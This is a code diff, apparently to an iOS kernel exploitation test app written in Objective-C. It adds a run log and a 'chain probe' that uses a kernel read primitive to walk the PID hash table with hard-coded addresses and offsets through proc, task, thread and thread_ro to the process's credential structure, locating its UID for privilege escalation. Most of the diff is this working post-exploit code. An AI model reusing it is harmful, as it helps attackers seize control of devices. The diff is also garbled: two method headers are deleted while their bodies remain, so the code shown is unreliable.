@@ -30,6 +30,7 @@ static NSString *SystemValue(const char *name)
 @property(nonatomic) BOOL logFlushPending;
 @property(nonatomic) BOOL running;
 @property(nonatomic) BOOL autoStarted;
+@property(nonatomic) BOOL suppressRunLog;
 @end
 
 @implementation TerminusViewController
@@ -56,6 +57,7 @@ static NSString *SystemValue(const char *name)
     self.output.alwaysBounceVertical = YES;
     self.output.text = self.headerText;
     self.pendingLogs = [NSMutableArray array];
+    [self loadPreviousRunLog];
 
     self.runButton = [UIButton buttonWithType:UIButtonTypeSystem];
     self.runButton.translatesAutoresizingMaskIntoConstraints = NO;
@@ -96,8 +98,57 @@ static NSString *SystemValue(const char *name)
     [self run];
 }
 
-- (void)appendNow:(NSString *)line
+
+- (NSString *)runLogPath
 {
+    NSArray<NSString *> *directories = NSSearchPathForDirectoriesInDomains(
+        NSDocumentDirectory, NSUserDomainMask, YES);
+    if (!directories.count) return nil;
+    return [directories.firstObject stringByAppendingPathComponent:@"terminus_run.log"];
+}
+
+- (void)writeRunLog:(NSString *)line
+{
+    if (self.suppressRunLog || !line.length) return;
+    NSString *path = [self runLogPath];
+    if (!path.length) return;
+    NSFileManager *manager = [NSFileManager defaultManager];
+    if (![manager fileExistsAtPath:path]) {
+        [manager createFileAtPath:path contents:[NSData data] attributes:nil];
+    }
+    NSFileHandle *handle = [NSFileHandle fileHandleForWritingAtPath:path];
+    if (!handle) return;
+    @try {
+        [handle seekToEndOfFile];
+        NSString *payload = [line stringByAppendingString:@"\n"];
+        [handle writeData:[payload dataUsingEncoding:NSUTF8StringEncoding]];
+        [handle synchronizeFile];
+    } @catch (NSException *exception) {
+        // le journal fichier est best effort : ne jamais interrompre la sonde
+    }
+    [handle closeFile];
+}
+
+- (void)loadPreviousRunLog
+{
+    NSString *path = [self runLogPath];
+    if (!path.length) return;
+    NSData *data = [NSData dataWithContentsOfFile:path];
+    if (!data.length) return;
+    NSString *text = [[NSString alloc] initWithData:data
+                                           encoding:NSUTF8StringEncoding];
+    self.suppressRunLog = YES;
+    if (text.length) {
+        [self appendNow:@"===== PREVIOUS RUN (journal fichier) ====="];
+        [self appendNow:text];
+    }
+    self.suppressRunLog = NO;
+    [[NSFileManager defaultManager] createFileAtPath:path
+                                            contents:[NSData data]
+                                          attributes:nil];
+}
+{
+    [self writeRunLog:line];
     self.output.text = [self.output.text stringByAppendingFormat:@"%@\n", line];
     [self.output scrollRangeToVisible:NSMakeRange(self.output.text.length, 0)];
 }
@@ -841,7 +892,226 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
     return descriptors ? KRWStatusOK : KRWStatusVerificationFailed;
 }
 
-- (int)runGlobalProbe
+
+- (BOOL)chainLooksLikeKernelPointer:(uint64_t)value
+{
+    if (!value) return NO;
+    return (value & 0xfffffc0000000000ULL) == 0xfffffc0000000000ULL;
+}
+
+- (int)runChainProbe
+{
+    KRWInfo info = krw_info();
+    uint64_t slide = info.kernelSlide;
+    pid_t wanted = getpid();
+    uint32_t currentUID = (uint32_t)getuid();
+
+    int status = krw_kread_bulk_session_begin();
+    if (status != KRWStatusOK) {
+        [self append:[NSString stringWithFormat:
+            @"CHAIN bulk session begin failed: %@", krw_last_error()]];
+        return status;
+    }
+
+    uint64_t kernelMagic = 0;
+    int magicStatus = krw_kreadbuf(info.kernelBase, &kernelMagic,
+                                   sizeof(kernelMagic));
+    [self append:[NSString stringWithFormat:
+        @"CHAIN guard kernel_base=%@ magic=0x%08x status=%d slide=0x%llx "
+        @"uid=%u",
+        [NSString stringWithFormat:@"%#llx", info.kernelBase],
+        (uint32_t)(kernelMagic & 0xffffffffULL), magicStatus, slide,
+        currentUID]];
+    if (magicStatus != KRWStatusOK ||
+        (kernelMagic & 0xffffffffULL) != 0xfeedfacfULL) {
+        [self append:@"CHAIN aborted: kernel base magic invalid"];
+        return KRWStatusVerificationFailed;
+    }
+
+    // Descripteur du hash PID : globale image mesuree a 0xfffffff00b834318.
+    const uint64_t descriptorStatic = UINT64_C(0xfffffff00b834318);
+    uint64_t descriptor = 0;
+    int descStatus = krw_kreadbuf(descriptorStatic + slide, &descriptor,
+                                   sizeof(descriptor));
+    unsigned shift = (unsigned)((descriptor >> 48) & 0x3fULL);
+    uint64_t table = descriptor | UINT64_C(0x00ff000000000000);
+    uint64_t mask = (shift >= 1 && shift <= 63) ? (UINT64_MAX >> shift) : 0;
+    [self append:[NSString stringWithFormat:
+        @"CHAIN descriptor=%#llx status=%d shift=%u table=%#llx mask=%#llx",
+        descriptor, descStatus, shift, table, mask]];
+    if (descStatus != KRWStatusOK || mask < 7) {
+        [self append:@"CHAIN aborted: descriptor invalid"];
+        return KRWStatusVerificationFailed;
+    }
+
+    uint32_t h = (uint32_t)wanted;
+    h ^= h >> 16;
+    h *= 0x7feb352dU;
+    h ^= h >> 15;
+    h *= 0x846ca68bU;
+    h ^= h >> 16;
+    uint64_t bucket = h & mask;
+    uint64_t link = 0;
+    int bucketStatus = krw_kreadbuf(table + bucket * sizeof(uint64_t), &link,
+                                    sizeof(link));
+    [self append:[NSString stringWithFormat:
+        @"CHAIN pid=%d hash=%#x bucket=%#llx read=%d link=%#llx", wanted, h,
+        bucket, bucketStatus, link]];
+    if (bucketStatus != KRWStatusOK || !link) {
+        [self append:@"CHAIN aborted: bucket vide"];
+        return KRWStatusVerificationFailed;
+    }
+
+    uint64_t entry = 0;
+    uint64_t roPointer = 0;
+    unsigned visited = 0;
+    for (unsigned step = 0; step < 32; ++step) {
+        uint64_t candidate = link - UINT64_C(0x10);
+        uint32_t pidWord = 0;
+        uint64_t ro = 0;
+        uint64_t next = 0;
+        int sPid = krw_kreadbuf(candidate + 0x28, &pidWord, sizeof(pidWord));
+        int sRo = krw_kreadbuf(candidate + 0x18, &ro, sizeof(ro));
+        int sNext = krw_kreadbuf(candidate + 0x20, &next, sizeof(next));
+        [self append:[NSString stringWithFormat:
+            @"CHAIN step=%u link=%#llx entry=%#llx pid+%#x=%u ro=%#llx "
+            @"next=%#llx status=%d/%d/%d",
+            step, link, candidate, 0x28, pidWord, ro, next, sPid, sRo,
+            sNext]];
+        ++visited;
+        if (sPid == KRWStatusOK && sRo == KRWStatusOK &&
+            pidWord == (uint32_t)wanted) {
+            entry = candidate;
+            roPointer = ro;
+            break;
+        }
+        uint64_t nextLink = 0;
+        if (krw_kreadbuf(candidate + 0x10, &nextLink, sizeof(nextLink)) !=
+            KRWStatusOK) {
+            break;
+        }
+        if (!nextLink || nextLink == link) break;
+        link = nextLink;
+    }
+    if (!entry) {
+        [self append:[NSString stringWithFormat:
+            @"CHAIN entree introuvable apres %u maillons", visited]];
+        return KRWStatusVerificationFailed;
+    }
+
+    // Objet type 5 (proc_ro) : owner +0x08, task +0x10, chain +0x70.
+    uint64_t owner = 0;
+    uint64_t taskPointer = 0;
+    uint64_t roBack = 0;
+    int sOwner = krw_kreadbuf(roPointer + 0x08, &owner, sizeof(owner));
+    int sTask = krw_kreadbuf(roPointer + 0x10, &taskPointer,
+                             sizeof(taskPointer));
+    int sBack = krw_kreadbuf(roPointer + 0x70, &roBack, sizeof(roBack));
+    [self append:[NSString stringWithFormat:
+        @"CHAIN proc_ro=%#llx owner=%#llx task=%#llx back=%#llx "
+        @"status=%d/%d/%d",
+        roPointer, owner, taskPointer, roBack, sOwner, sTask, sBack]];
+    if (sOwner != KRWStatusOK || !owner ||
+        ![self chainLooksLikeKernelPointer:owner]) {
+        [self append:@"CHAIN aborted: owner de proc_ro illisible"];
+        return KRWStatusVerificationFailed;
+    }
+
+    // struct proc : p_pid +0x60, p_comm +0x55c, p_name +0x56d.
+    uint32_t procPid = 0;
+    int sProcPid = krw_kreadbuf(owner + 0x60, &procPid, sizeof(procPid));
+    char comm[32];
+    memset(comm, 0, sizeof(comm));
+    int sComm = krw_kreadbuf(owner + 0x55c, comm, 17);
+    char name[48];
+    memset(name, 0, sizeof(name));
+    int sName = krw_kreadbuf(owner + 0x56d, name, 33);
+    [self append:[NSString stringWithFormat:
+        @"CHAIN proc=%#llx pid+%#x=%u (attendu %d) comm=\"%s\" name=\"%s\" "
+        @"status=%d/%d/%d",
+        owner, 0x60, procPid, wanted,
+        sComm == KRWStatusOK ? comm : "?", sName == KRWStatusOK ? name : "?",
+        sProcPid, sComm, sName]];
+
+    if (!taskPointer || ![self chainLooksLikeKernelPointer:taskPointer]) {
+        [self append:@"CHAIN aborted: task absent"];
+        return KRWStatusVerificationFailed;
+    }
+
+    // struct task : map +0x28, threads +0x50 (offsets du duo, a confirmer).
+    uint64_t taskMap = 0;
+    int sMap = krw_kreadbuf(taskPointer + 0x28, &taskMap, sizeof(taskMap));
+    uint64_t taskThreads = 0;
+    int sThreads = krw_kreadbuf(taskPointer + 0x50, &taskThreads,
+                                sizeof(taskThreads));
+    [self append:[NSString stringWithFormat:
+        @"CHAIN task=%#llx map+%#x=%#llx status=%d threads+%#x=%#llx "
+        @"status=%d",
+        taskPointer, 0x28, taskMap, sMap, 0x50, taskThreads, sThreads]];
+
+    if (![self chainLooksLikeKernelPointer:taskThreads]) {
+        [self append:@"CHAIN: pas de thread lisible dans task+0x50"];
+        [self append:[NSString stringWithFormat:
+            @"CHAIN probe done visited=%u proc=%#llx", visited, owner]];
+        return KRWStatusOK;
+    }
+
+    // struct thread : t_ro +0x428 (table duo), autres reperes pour recadrer.
+    uint64_t thread = taskThreads;
+    uint64_t t418 = 0;
+    uint64_t t428 = 0;
+    uint64_t t460 = 0;
+    uint64_t t500 = 0;
+    int s418 = krw_kreadbuf(thread + 0x418, &t418, sizeof(t418));
+    int s428 = krw_kreadbuf(thread + 0x428, &t428, sizeof(t428));
+    int s460 = krw_kreadbuf(thread + 0x460, &t460, sizeof(t460));
+    int s500 = krw_kreadbuf(thread + 0x500, &t500, sizeof(t500));
+    [self append:[NSString stringWithFormat:
+        @"CHAIN thread=%#llx +0x418=%#llx +0x428=%#llx +0x460=%#llx "
+        @"+0x500=%#llx status=%d/%d/%d/%d",
+        thread, t418, t428, t460, t500, s418, s428, s460, s500]];
+
+    if (![self chainLooksLikeKernelPointer:t428]) {
+        [self append:@"CHAIN: thread_ro introuvable a +0x428"];
+        [self append:[NSString stringWithFormat:
+            @"CHAIN probe done visited=%u proc=%#llx", visited, owner]];
+        return KRWStatusOK;
+    }
+
+    // thread_ro : credential +0x08 ; ucred : uid +0x18, gid +0x1c.
+    uint64_t credential = 0;
+    int sCred = krw_kreadbuf(t428 + 0x08, &credential, sizeof(credential));
+    [self append:[NSString stringWithFormat:
+        @"CHAIN thread_ro=%#llx credential=%#llx status=%d", t428, credential,
+        sCred]];
+    if (![self chainLooksLikeKernelPointer:credential]) {
+        [self append:@"CHAIN: credential introuvable"];
+        [self append:[NSString stringWithFormat:
+            @"CHAIN probe done visited=%u proc=%#llx", visited, owner]];
+        return KRWStatusOK;
+    }
+
+    uint8_t credentialWindow[0x40];
+    memset(credentialWindow, 0, sizeof(credentialWindow));
+    int sWindow = krw_kreadbuf(credential, credentialWindow,
+                               sizeof(credentialWindow));
+    [self append:[NSString stringWithFormat:
+        @"CHAIN credential=%#llx window status=%d uid courant=%u", credential,
+        sWindow, currentUID]];
+    for (unsigned offset = 0; offset + 4 <= sizeof(credentialWindow);
+         offset += 4) {
+        uint32_t word = 0;
+        memcpy(&word, credentialWindow + offset, 4);
+        if (word > 0xffff) continue;
+        [self append:[NSString stringWithFormat:
+            @"CHAIN credential+%#x = %u%@", offset, word,
+            word == currentUID ? @" <== UID" : @""]];
+    }
+    [self append:[NSString stringWithFormat:
+        @"CHAIN probe done visited=%u proc=%#llx task=%#llx", visited, owner,
+        taskPointer]];
+    return KRWStatusOK;
+}
 {
     NSString *raw = [NSProcessInfo.processInfo.environment
         objectForKey:@"KRW_GLOBAL_CANDIDATES"];
@@ -1038,6 +1308,20 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             }
             [self appendStage:@"PASS"];
             [self append:@"PID hash probe finished."];
+            [self finish:KRWStatusOK];
+            return;
+        }
+        if ([arguments containsObject:@"--chain-probe"]) {
+            [self setRunTitle:@"TESTING"];
+            [self appendStage:@"2/2  chain probe"];
+            int chainStatus = [self runChainProbe];
+            if (chainStatus != KRWStatusOK) {
+                [self appendStage:@"FAIL"];
+                [self finish:chainStatus];
+                return;
+            }
+            [self appendStage:@"PASS"];
+            [self append:@"Chain probe finished."];
             [self finish:KRWStatusOK];
             return;
         }
